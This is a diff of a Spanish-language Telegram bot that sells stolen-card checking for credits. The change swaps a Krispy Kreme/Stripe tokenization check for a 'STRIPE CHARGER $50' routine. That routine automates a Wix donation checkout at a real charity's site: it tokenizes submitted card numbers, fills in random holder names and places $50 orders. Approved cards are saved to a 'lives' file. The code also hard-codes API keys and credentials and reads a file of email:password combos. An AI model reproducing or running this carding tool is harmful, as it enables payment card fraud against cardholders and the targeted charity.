@@ -1,16 +1,14 @@
 #!/usr/bin/env python3
 from datetime import datetime
-import io
 import json
 import os
-from pathlib import Path
 import queue
 import random
 import re
 import sys
 import threading
 import time
-from typing import List
+import uuid
 import requests
 from telebot import apihelper, TeleBot
 from telebot.types import InlineKeyboardButton, InlineKeyboardMarkup
@@ -67,14 +65,12 @@ DATA_DIR = os.path.join(BASE_DIR, "data") if os.path.exists(os.path.join(BASE_DI
 os.makedirs(DATA_DIR, exist_ok=True)
 
 ARCHIVO_CLIENTES = os.path.join(DATA_DIR, "clientes.txt")
-
-# 👇 CORREGIDO: Ahora se guardan dentro de la carpeta /data del volumen persistente
-LIVES_FILE = os.path.join(DATA_DIR, "lives.txt")
-FAIL_FILE = os.path.join(DATA_DIR, "fail.txt")
+LIVES_FILE = os.path.join(DATA_DIR, "lives_stripe_charger_50.txt")
+FAIL_FILE = os.path.join(DATA_DIR, "fail_stripe_charger_50.txt")
 
 creditos_lock = threading.Lock()
 
-COSTO_SUCCESS = 4
+COSTO_SUCCESS = 5
 COSTO_FAIL = 0
 CREDITOS_INICIALES = 40  # 🎁 Créditos gratis para nuevos usuarios
 
@@ -127,13 +123,13 @@ def registrar_usuario(user_id, username):
         clientes = cargar_clientes()
         user_str = str(user_id)
         clean_uname = (username or "anonimo").lstrip("@")
-        
+
         if user_str in clientes:
             if clientes[user_str]["username"] != clean_uname:
                 clientes[user_str]["username"] = clean_uname
                 guardar_clientes(clientes)
             return False, clientes[user_str]["creditos"]
-        
+
         clientes[user_str] = {"username": clean_uname, "creditos": CREDITOS_INICIALES}
         guardar_clientes(clientes)
 
@@ -151,7 +147,7 @@ def modificar_creditos_por_identificador(identificador, cantidad):
     with creditos_lock:
         clientes = cargar_clientes()
         id_buscado = str(identificador).strip().lstrip("@")
-        
+
         user_key = None
         if id_buscado in clientes:
             user_key = id_buscado
@@ -160,14 +156,14 @@ def modificar_creditos_por_identificador(identificador, cantidad):
                 if data["username"].lower() == id_buscado.lower():
                     user_key = uid
                     break
-        
+
         if not user_key:
             return False, "Usuario no encontrado en la base de datos."
-        
+
         clientes[user_key]["creditos"] += cantidad
         if clientes[user_key]["creditos"] < 0:
             clientes[user_key]["creditos"] = 0
-            
+
         nuevo_saldo = clientes[user_key]["creditos"]
         guardar_clientes(clientes)
         return True, (user_key, clientes[user_key]["username"], nuevo_saldo)
@@ -191,6 +187,15 @@ def cobrar_creditos_por_resultado(user_id, es_exito):
         return 0, costo
 
 
+def formatear_mes_gate(mes_str: str) -> str:
+    """Deja el mes en un solo dígito (1-9) excepto 10, 11 y 12."""
+    mes_limpio = mes_str.strip()
+    if mes_limpio.isdigit():
+        mes_int = int(mes_limpio)
+        if mes_int in (10, 11, 12):
+            return str(mes_int)
+        return str(mes_int)
+    return mes_limpio
 
 
 def validar_tarjeta(cc, mes, anio, cvv):
@@ -224,8 +229,8 @@ def notificar_usuarios_en_espera():
         for u_id in list(usuarios_espera_alerta):
             try:
                 bot.send_message(
-                    u_id, 
-                    "🔔 <b>¡El sistema ya está libre!</b> Ya puedes enviar tu nuevo lote de tarjetas.", 
+                    u_id,
+                    "🔔 <b>¡El sistema ya está libre!</b> Ya puedes enviar tu nuevo lote de tarjetas.",
                     parse_mode="HTML"
                 )
             except Exception:
@@ -235,7 +240,7 @@ def notificar_usuarios_en_espera():
 
 def obtener_menu_principal():
     markup = InlineKeyboardMarkup()
-    btn_check = InlineKeyboardButton("⚡ CHECK_CCS (API STRIPE)", callback_data="btn_check_ccs")
+    btn_check = InlineKeyboardButton("⚡ STRIPE CHARGER $50", callback_data="btn_check_ccs")
     btn_saldo = InlineKeyboardButton("💰 Mis Créditos", callback_data="btn_saldo")
     btn_instrucciones = InlineKeyboardButton("📖 Instrucciones", callback_data="btn_instrucciones")
     btn_formato = InlineKeyboardButton("📌 Formato Correcto", url="https://t.me/filtro_carbon_bot")
@@ -251,7 +256,7 @@ def obtener_menu_principal():
 def generar_resumen_proceso(user_id=None):
     saldo_actual = obtener_saldo(user_id) if user_id else "N/A"
     resumen = (
-        "📊 <b>RESUMEN DEL PROCESO</b>\n"
+        "📊 <b>RESUMEN DEL PROCESO (STRIPE CHARGER $50)</b>\n"
         "─────────────────────────\n"
         f"<b>Total procesadas:</b> {estado['procesados']}/{estado['total']}\n"
         f"✅ <b>SUCCESS:</b> {estado['exitosos']}\n"
@@ -265,8 +270,8 @@ def generar_resumen_proceso(user_id=None):
 
 def generar_informe_propietario():
     saldo_usuario = obtener_saldo(estado["user_id_actual"]) if estado["user_id_actual"] else "N/A"
-    
-    informe = f"🏁 <b>REPORTES Y RESULTADOS DE LOTE</b>\n"
+
+    informe = f"🏁 <b>REPORTES Y RESULTADOS DE LOTE (STRIPE CHARGER $50)</b>\n"
     informe += f"👤 <b>Usuario:</b> @{estado['usuario_actual']} (<code>{estado['user_id_actual']}</code>)\n"
     informe += f"💰 <b>Saldo restante:</b> {saldo_usuario} cr.\n"
     informe += f"📊 <b>Totales:</b> {estado['procesados']}/{estado['total']} (✅ {estado['exitosos']} | ❌ {estado['fallidos']})\n\n"
@@ -317,128 +322,353 @@ def solicitar_datos_ccs(chat_id, user_id):
 
     msg = bot.send_message(
         chat_id,
-        f"📋 <b>Gate Stripe API Active</b>\n"
+        f"📋 <b>Gate STRIPE CHARGER $50 Active</b>\n"
         f"💳 <b>Saldo disponible: {saldo} créditos</b>\n"
         f"<i>(Costo: {COSTO_SUCCESS} créditos por SUCCESS | Fails totalmente GRATIS)</i>\n\n"
-        "Envía tus tarjetas en formato <code>CC|MM|AAAA|CVV</code> o sube un archivo <code>.txt</code>:\n"
-        "<i>(Si tu lista está desordenada, puedes formatearla con @filtro_carbon_bot)</i>",
+        "Envía tus tarjetas o sube un archivo <code>.txt</code> en formato:\n"
+        "<code>CC|MM|AAAA|CVV</code>\n"
+        "<i>(El mes de 1 dígito se enviará sin cero a la izquierda; 10, 11 y 12 se mantienen en 2 dígitos)</i>",
         parse_mode="HTML",
     )
     bot.register_next_step_handler(msg, recibir_datos_lote)
 
 
+def extraer_valor_lr(texto: str, izq: str, der: str) -> str:
+    idx_izq = texto.find(izq)
+    if idx_izq == -1:
+        return ""
+    inicio = idx_izq + len(izq)
+    idx_der = texto.find(der, inicio)
+    if idx_der == -1:
+        return ""
+    return texto[inicio:idx_der]
+
+
 def procesar_tarjeta_api(correo, password, linea_cc):
     try:
         cc_partes = linea_cc.split("|")
-        cc = cc_partes[0]
-        mm = cc_partes[1]
-        yyyy = cc_partes[2]
-        ccv = cc_partes[3]
+        cc = cc_partes[0].strip()
+        mm = formatear_mes_gate(cc_partes[1])
+        yyyy = cc_partes[2].strip()
+        ccv = cc_partes[3].strip()
+        linea_envio = f"{cc}|{mm}|{yyyy}|{ccv}"
     except IndexError:
         return False, "Formato incorrecto en la línea de tarjeta"
 
-    ultimos_4 = cc[-4:]
-    timestamp_str = datetime.now().strftime("%Y-%m-%dT%H:%M:%S")
-
-    signature = "536d78c71f0010d53a48beb0d6935c47"
-    credential_pwd = (
-        "JN84D5Gvhn946voUKVivpiPKZKjpvK0qPSVo/A285gNDM+OuHRnV/+"
-        "HyiRIQGmy67lleTpPG7M35VJe15FLrZA=="
-    )
-
     session = requests.Session()
-
-    stripe_url = "https://api.stripe.com/v1/tokens"
-    stripe_headers = {
-        "Host": "api.stripe.com",
-        "Content-Type": "application/x-www-form-urlencoded",
+    headers_base_157 = {
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36",
+        "Accept": "application/json, text/plain, */*",
+        "Accept-Language": "es-419,es;q=0.9",
         "Accept-Encoding": "gzip, deflate, br",
-        "Stripe-Version": "2020-08-27",
-        "User-Agent": "KrispyKreme/1 CFNetwork/3826.500.111.2.2 Darwin/24.4.0",
-        "Connection": "keep-alive",
-        "Accept": "*/*",
-        "Accept-Language": "es-MX,es-419;q=0.9,es;q=0.8",
-        "X-Stripe-User-Agent": '{"type":"iPad11,6","os_version":"18.4","bindings_version":"24.14.0","vendor_identifier":"3B576E16-E88C-4CBC-A3A0-E0490F33025C","lang":"objective-c","model":"iPad"}',
-        "Authorization": "Bearer pk_live_51OjVj8FXiwuOsp7TTDvOZMPwEf81Jf8vmLt0pj9Mip3RcjHQIMyV4FIV9UKdIKY9WBY0GiFd1Oo2NY4Dpd0L3VrR00XBj375RZ",
+        "Sec-Ch-Ua": '"Chromium";v="157", "Not-A.Brand";v="99"',
+        "Sec-Ch-Ua-Mobile": "?0",
+        "Sec-Ch-Ua-Platform": '"Windows"',
+        "Priority": "u=1, i",
     }
-    stripe_payload = f"card[cvc]={ccv}&card[exp_month]={mm}&card[exp_year]={yyyy}&card[name]=Juan%20Perez&card[number]={cc}&payment_user_agent=stripe-ios/24.14.0%3B%20variant.payments-ui%3B%20STPPaymentCardTextField"
-
-    try:
-        resp_stripe = session.post(stripe_url, headers=stripe_headers, data=stripe_payload, timeout=15)
-        stripe_json = resp_stripe.json()
-        card_token_id = stripe_json.get("id")
-        if not card_token_id:
-            error_msg = stripe_json.get("error", {}).get("message", "Error al generar token en Stripe")
-            return False, error_msg
-    except Exception as e:
-        return False, f"Excepción en Stripe: {e}"
-
-    krispy_url = "https://krispykreme.adomicil.io/Payment/Card/Add"
-    krispy_payload = {
-        "Data": {
-            "Card": {
-                "CardIsCredit": True,
-                "CardNoExt": "",
-                "CardStreet": "",
-                "CardExpirationYear": yyyy,
-                "DeviceId": card_token_id,
-                "CardLast4": ultimos_4,
-                "CardExpirationMonth": mm,
-                "CardPhone": "2481709250",
-                "CardNoInt": "",
-                "CardZipCode": "",
-                "CardEmail": correo,
-                "CardNeighborhood": "",
-                "CardToken": card_token_id,
-                "CardMunicipality": "",
-                "CardBankName": "Jpmorgan Chase Bank N.A.",
-                "CardBrand": "visa",
-                "CardHolderName": "Juan Perez",
-                "Cardcvv": ccv,
-            }
-        },
-        "Auth": {
-            "CredentialPlatform": "mail",
-            "Signature": signature,
-            "CredentialData": correo,
-            "CredentialPwd": credential_pwd,
-            "Timestamp": timestamp_str,
-            "CredentialLogin": correo,
-        },
-    }
-    krispy_headers = {
-        "Host": "krispykreme.adomicil.io",
-        "Content-Type": "application/json; charset=UTF-8",
-        "x-language": "es",
-        "Connection": "keep-alive",
+    headers_chrome_80 = {
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
+        "Pragma": "no-cache",
         "Accept": "*/*",
-        "Accept-Language": "es-MX,es-419;q=0.9,es;q=0.8",
-        "User-Agent": "KrispyKreme/1 CFNetwork/3826.500.111.2.2 Darwin/24.4.0",
     }
 
     try:
-        resp_krispy = session.post(
-            krispy_url,
-            headers=krispy_headers,
-            data=json.dumps(krispy_payload),
-            timeout=15,
+        # 1. get_token
+        resp_tok = session.get(
+            "https://www.ecopil.org/_api/v1/access-tokens",
+            headers=headers_chrome_80,
+            timeout=15
         )
-        krispy_json = resp_krispy.json()
-        response_data = krispy_json.get("Response", {})
-        return_code = response_data.get("ReturnCode", 500)
-        return_message = response_data.get("ReturnMessage", "Desconocido")
+        source_tok = resp_tok.text
+        tokencart = extraer_valor_lr(source_tok, '"intId":-666,"accessToken":"', '"},"')
+        tokee4444 = extraer_valor_lr(source_tok, '"intId":27,"accessToken":"', '"},"')
+        if not tokee4444:
+            return False, "No se pudo obtener TOKEE4444"
 
-        if return_code == 200 or "exito" in return_message.lower():
-            with open(LIVES_FILE, "a", encoding="utf-8") as f:
-                f.write(f"{linea_cc} | {return_message}\n")
-            return True, return_message
-        else:
+        # 2. GET_TOKEN_FINAL (calculate cart)
+        calc_payload = json.dumps({"cartId": "8b68ca0b-0467-4859-9d7a-4911045c239c"})
+        calc_headers = {
+            **headers_base_157,
+            "Host": "www.ecopil.org",
+            "Content-Length": str(len(calc_payload)),
+            "X-Wix-Consistent": "sQrSaQAAAaIegHVb.7cb3358e:5",
+            "X-Wix-Bi-Gateway": "environment=js-sdk,package-name=@wix/auto_sdk_ecom_cart-v-2,method-fqn=wix.ecom.cart.v2.CartService.CalculateCart,entity=wix.ecom.v2.cart",
+            "Authorization": tokee4444,
+            "X-Wix-Linguist": "es|es-mx|true|2f619a52-6386-4e90-ae3c-dbe41a8e00a4",
+            "Content-Type": "application/json",
+            "Origin": "https://www.ecopil.org",
+            "Sec-Fetch-Site": "same-origin",
+            "Sec-Fetch-Mode": "cors",
+            "Sec-Fetch-Dest": "empty",
+            "Referer": "https://www.ecopil.org/_partials/wix-thunderbolt/dist/clientWorker.9c5468d5.bundle.min.js",
+        }
+        resp_calc = session.post(
+            "https://www.ecopil.org/_api/cart-v2/v2/carts/8b68ca0b-0467-4859-9d7a-4911045c239c/calculate",
+            headers=calc_headers,
+            data=calc_payload,
+            timeout=15
+        )
+        try:
+            calc_json = resp_calc.json()
+            price_verification_token = calc_json.get("priceVerificationToken", "")
+        except Exception:
+            price_verification_token = ""
+
+        # 3. GEN_TOKEN_CC
+        gen_payload = json.dumps({
+            "cvv": ccv,
+            "creditCard": {
+                "number": cc,
+                "expiration": {
+                    "month": int(mm),
+                    "year": int(yyyy)
+                },
+                "additionalInformation": {
+                    "holderName": "juan perez lopez"
+                },
+                "billingAddress": {}
+            }
+        })
+        gen_headers = {
+            **headers_base_157,
+            "Host": "cashier-pci.wixapps.net",
+            "Content-Length": str(len(gen_payload)),
+            "X-Wix-Brand": "wix",
+            "Authorization": tokee4444,
+            "Commonconfig": "%7B%22brand%22%3A%22wix%22%2C%22host%22%3A%22VIEWER%22%2C%22BSI%22%3A%226979c8f3-3d07-4e4a-af98-f893132d521c%7C1%22%2C%22siteRevision%22%3A%223213%22%2C%22renderingFlow%22%3A%22NONE%22%2C%22language%22%3A%22es%22%2C%22locale%22%3A%22es-mx%22%2C%22currency%22%3A%22MXN%22%7D",
+            "Content-Type": "application/json",
+            "Origin": "https://cashier-pci.wixapps.net",
+            "Sec-Fetch-Site": "same-origin",
+            "Sec-Fetch-Mode": "cors",
+            "Sec-Fetch-Dest": "empty",
+            "Referer": "https://cashier-pci.wixapps.net/card-form?locale=es&providerId=com.stripe&parentOrigin=https%3A%2F%2Fwww.ecopil.org&msid=390faaee-dafd-48eb-a4bc-38baeef05eb0&visitorId=f185bf8d-ff34-4f1b-b0ef-5e035180e55f&siteOwnerId=0a044b16-e087-4261-a5d3-460a61680769",
+            "Connection": "keep-alive",
+        }
+        resp_gen = session.post(
+            "https://cashier-pci.wixapps.net/_api/payment-gateway-web/tokenize/v2/tokens",
+            headers=gen_headers,
+            data=gen_payload,
+            timeout=15
+        )
+        source_gen = resp_gen.text
+
+        if (
+            '{"message":"Unexpected Payments exception","details":{}}' in source_gen
+            or '{"message":"Could not parse JSON","details":{}}' in source_gen
+        ):
             with open(FAIL_FILE, "a", encoding="utf-8") as f:
-                f.write(f"{linea_cc} | {return_message}\n")
-            return False, return_message
+                f.write(f"{linea_envio} | CUSTOM: Payments exception / parse error\n")
+            return False, "CUSTOM: Payments exception / parse error"
+
+        if '{"token":{"token":"' not in source_gen:
+            msg_err = source_gen.strip()[:120] or "Error al tokenizar tarjeta"
+            with open(FAIL_FILE, "a", encoding="utf-8") as f:
+                f.write(f"{linea_envio} | {msg_err}\n")
+            return False, msg_err
+
+        token_cc = extraer_valor_lr(source_gen, '{"token":{"token":"', '","')
+        if not token_cc:
+            with open(FAIL_FILE, "a", encoding="utf-8") as f:
+                f.write(f"{linea_envio} | Token CC vacío\n")
+            return False, "Token CC vacío"
+
+        # 4. get_visitor_id
+        idd2 = str(uuid.uuid4())
+        resp_vis = session.get(
+            f"https://www.ecopil.org/_api/v1/access-tokens?cacheBust={idd2}",
+            headers=headers_chrome_80,
+            timeout=15
+        )
+        try:
+            visitor_id2 = resp_vis.json().get("visitorId", "")
+        except Exception:
+            visitor_id2 = ""
+
+        # 5. GET_NAME
+        first_name = "Juan"
+        last_name = "Perez"
+        try:
+            resp_name = session.get(
+                "https://randomuser.me/api/?nat=es",
+                headers=headers_chrome_80,
+                timeout=10
+            )
+            results_name = resp_name.json().get("results", [])
+            if results_name:
+                nombre_obj = results_name[0].get("name", {})
+                first_name = nombre_obj.get("first", first_name)
+                last_name = nombre_obj.get("last", last_name)
+        except Exception:
+            pass
+
+        holder_name = f"{first_name} {last_name}".lower()
+
+        # 6. TOKEN_V2 (payment-details)
+        pay_details_payload = json.dumps({
+            "details": {
+                "paymentMethod": "creditCard",
+                "billingAddress": {},
+                "redirectTarget": "EMBEDDED",
+                "installments": 1,
+                "card": {
+                    "numberToken": token_cc,
+                    "securityCodeToken": token_cc,
+                    "holderName": holder_name,
+                    "expiryMonth": int(mm),
+                    "expiryYear": int(yyyy)
+                },
+                "buyerInfo": {
+                    "buyerId": visitor_id2,
+                    "buyerLanguage": "es"
+                },
+                "clientInfo": {
+                    "deviceFingerprint": "1fffc3f1c05eca4eb6255ae6ff1d3873"
+                }
+            }
+        })
+        pay_details_headers = {
+            **headers_base_157,
+            "Host": "www.ecopil.org",
+            "Content-Length": str(len(pay_details_payload)),
+            "X-Wix-Brand": "wix",
+            "Authorization": tokee4444,
+            "X-Xsrf-Token": "1795808007|b3EcUGuubvvB",
+            "Commonconfig": "%7B%22brand%22%3A%22wix%22%2C%22host%22%3A%22VIEWER%22%2C%22BSI%22%3A%226979c8f3-3d07-4e4a-af98-f893132d521c%7C1%22%2C%22siteRevision%22%3A%223213%22%2C%22renderingFlow%22%3A%22NONE%22%2C%22language%22%3A%22es%22%2C%22locale%22%3A%22es-mx%22%2C%22currency%22%3A%22MXN%22%7D",
+            "Content-Type": "application/json",
+            "Origin": "https://www.ecopil.org",
+            "Sec-Fetch-Site": "same-origin",
+            "Sec-Fetch-Mode": "cors",
+            "Sec-Fetch-Dest": "empty",
+            "Referer": "https://www.ecopil.org/checkout?checkoutId=8b68ca0b-0467-4859-9d7a-4911045c239c&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%2526campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true",
+        }
+        resp_details = session.post(
+            "https://www.ecopil.org/_api/payment-services-web/payments/v2/payment-details",
+            headers=pay_details_headers,
+            data=pay_details_payload,
+            timeout=15
+        )
+        try:
+            details_id = resp_details.json().get("detailsId", "")
+        except Exception:
+            details_id = ""
+
+        # 7. CARRO_TOKEN ($50 ONE_TIME)
+        cart_payload = json.dumps({
+            "cart": {
+                "settings": {
+                    "lockGiftCard": True,
+                    "lockCouponCode": True
+                },
+                "source": {
+                    "channelType": "OTHER_PLATFORM"
+                }
+            },
+            "catalogItems": [
+                {
+                    "catalogReference": {
+                        "appId": "333b456e-dd48-4d6b-b32b-9fd48d74e163",
+                        "catalogItemId": "2c882aa1-c6c2-4e62-b524-c300209c357f",
+                        "options": {
+                            "amount": 50,
+                            "frequency": "ONE_TIME"
+                        }
+                    },
+                    "quantity": 1
+                }
+            ]
+        })
+        cart_headers = {
+            **headers_base_157,
+            "Host": "www.ecopil.org",
+            "Content-Length": str(len(cart_payload)),
+            "X-Wix-Brand": "wix",
+            "Authorization": tokencart or tokee4444,
+            "Commonconfig": "%7B%22brand%22%3A%22wix%22%2C%22host%22%3A%22VIEWER%22%2C%22BSI%22%3A%224d432572-9526-4dab-b1e7-b4f017dd0b50%7C1%22%2C%22siteRevision%22%3A%223213%22%2C%22renderingFlow%22%3A%22NONE%22%2C%22language%22%3A%22es%22%2C%22locale%22%3A%22es-mx%22%7D",
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36",
+            "X-Wix-Linguist": "es|es-mx|true|390faaee-dafd-48eb-a4bc-38baeef05eb0",
+            "Content-Type": "application/json",
+            "Origin": "https://www.ecopil.org",
+            "Sec-Fetch-Site": "same-origin",
+            "Sec-Fetch-Mode": "cors",
+            "Sec-Fetch-Dest": "empty",
+            "Referer": "https://www.ecopil.org/_partials/wix-thunderbolt/dist/clientWorker.395ab825.bundle.min.js",
+        }
+        resp_cart = session.post(
+            "https://www.ecopil.org/_api/cart-v2/v2/carts",
+            headers=cart_headers,
+            data=cart_payload,
+            timeout=15
+        )
+        carro_tok = extraer_valor_lr(resp_cart.text, '{"id":"', '","createdDate"')
+
+        # 8. TESTEAR_CC (place-order)
+        place_payload = json.dumps({
+            "cartId": carro_tok,
+            "priceVerificationToken": price_verification_token,
+            "paymentToken": details_id,
+            "redirectUrls": {
+                "errorUrl": f"https://www.eorg/checkout?checkoutId={carro_tok}&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%26campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true&redirect=error",
+                "cancelUrl": f"https://www.ecopil.org/checkout?checkoutId={carro_tok}&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%26campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true&redirect=cancel",
+                "successUrl": "https://www.ecopil.org/donation-thank-you-page/?orderid={orderId}&campaignid=2c882aa1-c6c2-4e62-b524-c300209c357f",
+                "pendingUrl": "https://www.ecopil.org/donation-thank-you-page/?orderid={orderId}&campaignid=2c882aa1-c6c2-4e62-b524-c300209c357f"
+            },
+            "savePaymentMethod": False,
+            "delayCapture": False
+        })
+        place_headers = {
+            **headers_base_157,
+            "Host": "www.ecopil.org",
+            "Content-Length": str(len(place_payload)),
+            "X-Time-Budget": "30000",
+            "X-Wix-Bi-Gateway": "environment=js-sdk,package-name=@wix/auto_sdk_ecom_cart-v-2,method-fqn=wix.ecom.cart.v2.CartService.PlaceOrder,entity=wix.ecom.v2.cart",
+            "Authorization": tokee4444,
+            "X-Wix-Linguist": "es|es-mx|true|2f619a52-6386-4e90-ae3c-dbe41a8e00a4",
+            "Content-Type": "application/json",
+            "Origin": "https://www.ecopil.org",
+            "Sec-Fetch-Site": "same-origin",
+            "Sec-Fetch-Mode": "cors",
+            "Sec-Fetch-Dest": "empty",
+            "Referer": "https://www.ecopil.org/_partials/wix-thunderbolt/dist/clientWorker.9c5468d5.bundle.min.js",
+        }
+        resp_place = session.post(
+            f"https://www.ecopil.org/_api/cart-v2/v2/carts/{carro_tok}/place-order",
+            headers=place_headers,
+            data=place_payload,
+            timeout=20
+        )
+        source_place = resp_place.text
+
+        description = ""
+        completed = ""
+        try:
+            place_json = resp_place.json()
+            description = str(place_json.get("description", ""))
+            completed = str(place_json.get("completed", ""))
+        except Exception:
+            pass
+
+        detalle_str = f"completed={completed} | {description}".strip(" |") or source_place.strip()[:120]
+
+        if (
+            '"completed":true}' in source_place.replace(" ", "").lower()
+            or '"completed":true' in source_place.lower()
+            or "paymentResponseToken" in source_place
+        ):
+            with open(LIVES_FILE, "a", encoding="utf-8") as f:
+                f.write(f"{linea_envio} | {detalle_str}\n")
+            return True, detalle_str
+
+        if 'description":"Invalid payment status: DECLINED"' in source_place or "DECLINED" in source_place.upper():
+            with open(FAIL_FILE, "a", encoding="utf-8") as f:
+                f.write(f"{linea_envio} | {detalle_str}\n")
+            return False, detalle_str
+
+        with open(FAIL_FILE, "a", encoding="utf-8") as f:
+            f.write(f"{linea_envio} | {detalle_str}\n")
+        return False, detalle_str
 
     except Exception as e:
-        err_msg = f"Error en Krispy Kreme: {e}"
+        err_msg = f"Error en STRIPE CHARGER $50: {e}"
         with open(FAIL_FILE, "a", encoding="utf-8") as f:
             f.write(f"{linea_cc} | {err_msg}\n")
         return False, err_msg
@@ -468,8 +698,8 @@ def worker_principal():
                     with estado_lock:
                         estado["en_progreso"] = False
                     bot.send_message(
-                        chat_id, 
-                        f"⛔ <b>Proceso detenido:</b> Tu saldo actual es de <b>{saldo_actual} créditos</b> y necesitas al menos <b>{COSTO_SUCCESS} créditos</b> para continuar procesando.", 
+                        chat_id,
+                        f"⛔ <b>Proceso detenido:</b> Tu saldo actual es de <b>{saldo_actual} créditos</b> y necesitas al menos <b>{COSTO_SUCCESS} créditos</b> para continuar procesando.",
                         parse_mode="HTML"
                     )
                     break
@@ -488,7 +718,6 @@ def worker_principal():
                     estado["fallidos"] += 1
                     estado["lista_fallos"].append({"cc": linea_cc, "msg": mensaje_resultado})
 
-            # Notificación en tiempo real para el cliente (tanto Success como Fail)
             notificar_resultado_telegram(chat_id, exito, linea_cc, mensaje_resultado)
 
             with estado_lock:
@@ -497,8 +726,8 @@ def worker_principal():
                     if estado["procesados"] >= estado["total"]:
                         resumen_final = generar_resumen_proceso(user_id)
                         bot.send_message(
-                            chat_id, 
-                            "🏁 <b>¡Proceso completado con éxito!</b>\n\n" + resumen_final, 
+                            chat_id,
+                            "🏁 <b>¡Proceso completado con éxito!</b>\n\n" + resumen_final,
                             parse_mode="HTML"
                         )
                         notificar_propietario(generar_informe_propietario())
@@ -508,7 +737,7 @@ def worker_principal():
             print(f"Error en worker HTTP: {e}")
         finally:
             cola_tareas.task_done()
-        
+
         time.sleep(1)
 
 
@@ -544,7 +773,7 @@ def recibir_datos_lote(message):
         bot.send_message(chat_id, "⚠️ No se recibió texto válido.")
         return
 
-    patron = re.compile(r'(\d{15,16})[|/]?\s*(\d{2})[|/]\s*(\d{2,4})[|/]\s*(\d{3,4})')
+    patron = re.compile(r'(\d{15,16})\s*\|\s*(\d{1,2})\s*\|\s*(\d{2,4})\s*\|\s*(\d{3,4})')
 
     tarjetas_validas = []
     tarjetas_rechazadas = []
@@ -562,7 +791,8 @@ def recibir_datos_lote(message):
         es_valida, resultado = validar_tarjeta(cc, mes, anio, cvv)
 
         if es_valida:
-            linea_limpia = f"{cc}|{mes}|{resultado}|{cvv}"
+            mes_gate = formatear_mes_gate(mes)
+            linea_limpia = f"{cc}|{mes_gate}|{resultado}|{cvv}"
             tarjetas_validas.append(linea_limpia)
         else:
             tarjetas_rechazadas.append((linea, resultado))
@@ -575,7 +805,7 @@ def recibir_datos_lote(message):
 
     if not tarjetas_validas:
         bot.send_message(
-            chat_id, 
+            chat_id,
             "⛔ Ninguna tarjeta válida para procesar.\n\n"
             "💡 Si tienes un texto sin formato, usa @filtro_carbon_bot para ordenarlos.",
             parse_mode="HTML"
@@ -586,7 +816,7 @@ def recibir_datos_lote(message):
     if not os.path.exists(combos_path):
         bot.send_message(chat_id, "❌ No se encontró el archivo `combo.txt` en el servidor.")
         return
-    
+
     with open(combos_path, "r", encoding="utf-8") as f:
         combos = [l.strip() for l in f if ":" in l and l.strip()]
 
@@ -594,7 +824,6 @@ def recibir_datos_lote(message):
         bot.send_message(chat_id, "❌ El archivo `combo.txt` está vacío.")
         return
 
-    # 👇 LIMPIAR LA COLA DE TAREAS ANTES DE INSERTAR NUEVAS (Evita que se repitan procesos viejos)
     while not cola_tareas.empty():
         try:
             cola_tareas.get_nowait()
@@ -635,12 +864,12 @@ def recibir_datos_lote(message):
 
     bot.send_message(
         chat_id,
-        f"🚀 <b>Lote aceptado:</b> {len(tarjetas_validas)} tarjetas en cola (Stripe Gate API).",
+        f"🚀 <b>Lote aceptado:</b> {len(tarjetas_validas)} tarjetas en cola (STRIPE CHARGER $50).",
         parse_mode="HTML"
     )
 
     notificar_propietario(
-        f"🚀 <b>NUEVO CHEQUEO INICIADO</b>\n"
+        f"🚀 <b>NUEVO CHEQUEO INICIADO (STRIPE CHARGER $50)</b>\n"
         f"• <b>Usuario:</b> @{username} (<code>{user_id}</code>)\n"
         f"• <b>Total de CCs:</b> {len(tarjetas_validas)}"
     )
@@ -655,7 +884,7 @@ def cmd_start(message):
     msg = f"👋 ¡Hola {message.from_user.first_name}!\n\n"
     if creado:
         msg += f"🎉 <b>¡Bienvenido! Se te han otorgado {CREDITOS_INICIALES} créditos gratis</b> por registrarte.\n\n"
-    msg += f"💰 *Tus créditos actuales:* {saldo}\n\nUsa el menú para navegar."
+    msg += f"💰 <b>Tus créditos actuales:</b> {saldo}\n\nUsa el menú para navegar."
     bot.send_message(message.chat.id, msg, parse_mode="HTML", reply_markup=obtener_menu_principal())
 
 
@@ -772,7 +1001,7 @@ def cmd_anuncio(message):
 
     enviados = 0
     fallidos = 0
-    
+
     msg_estado = bot.send_message(message.chat.id, "📢 <b>Enviando anuncio masivo...</b>", parse_mode="HTML")
 
     for uid in list(clientes.keys()):
@@ -820,7 +1049,7 @@ def cmd_stop_proceso(message):
     bot.send_message(chat_id, "🛑 <b>El proceso ha sido detenido por el usuario.</b>", parse_mode="HTML")
     resumen_texto = generar_resumen_proceso(user_id)
     bot.send_message(chat_id, resumen_texto, parse_mode="HTML")
-    
+
     notificar_propietario(f"🛑 <b>Proceso detenido manualmente</b> por @{message.from_user.username or 'Anonimo'}")
     notificar_usuarios_en_espera()
 
@@ -836,22 +1065,23 @@ def callback_listener(call):
         pass
 
     if call.data == "btn_check_ccs":
-        solicitar_data = solicitar_datos_ccs(chat_id, user_id)
+        solicitar_datos_ccs(chat_id, user_id)
     elif call.data == "btn_saldo":
         saldo = obtener_saldo(user_id)
         bot.send_message(chat_id, f"💰 Tienes <b>{saldo}</b> créditos disponibles.", parse_mode="HTML")
